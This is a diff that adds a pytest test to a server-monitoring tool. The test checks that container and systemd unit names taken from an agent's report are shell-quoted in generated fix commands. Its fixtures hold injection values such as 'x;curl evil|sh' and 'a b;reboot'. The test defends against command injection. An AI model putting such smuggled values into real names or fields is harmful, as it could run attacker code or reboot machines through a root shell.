@@ -265,3 +265,17 @@ async def test_api_gives_advice(client, auth_headers):
     srv = next(x for x in (await client.get("/api/servers", headers=auth_headers)).json() if x["id"] == sid)
     assert [a["kind"] for a in srv["os_advice"]] == ["eol", "security"]
     assert srv["last_report"]["os_upd"]["security"] == 2
+
+
+def test_fix_commands_quote_names_from_report(monkeypatch):
+    """Имена контейнеров и юнитов - из отчета агента, а команду человек копирует в root-шелл:
+    "x;curl ..|sh" в имени не должно стать его командой. Обычные имена - как раньше, без кавычек."""
+    from app import reboot_survive
+    monkeypatch.setattr(reboot_survive, "units", lambda rep, now: [{"unit": "ok@1.service"}, {"unit": "a b;reboot"}])
+    rep = {"os": "Ubuntu 24.04.1 LTS", "os_upd": _upd(reboot=True, reboot_ts=T - 10 * DAY, reboot_pkgs=["linux-image"]),
+           "docker": {"access": True, "containers": [
+               {"name": "cadvisor", "image": "x", "state": "running", "policy": "no", "status": "Up 2 years"},
+               {"name": "x;curl evil|sh", "image": "y", "state": "running", "policy": "no", "status": "Up 2 days"}]}}
+    steps = {s["id"]: s.get("cmd") for s in {a["kind"]: a["fix"] for a in os_support.advice(rep, NOW)}["reboot"]}
+    assert steps["noboot_docker"] == "sudo docker update --restart unless-stopped cadvisor 'x;curl evil|sh'"
+    assert steps["noboot_units"] == "sudo systemctl enable ok@1.service 'a b;reboot'"
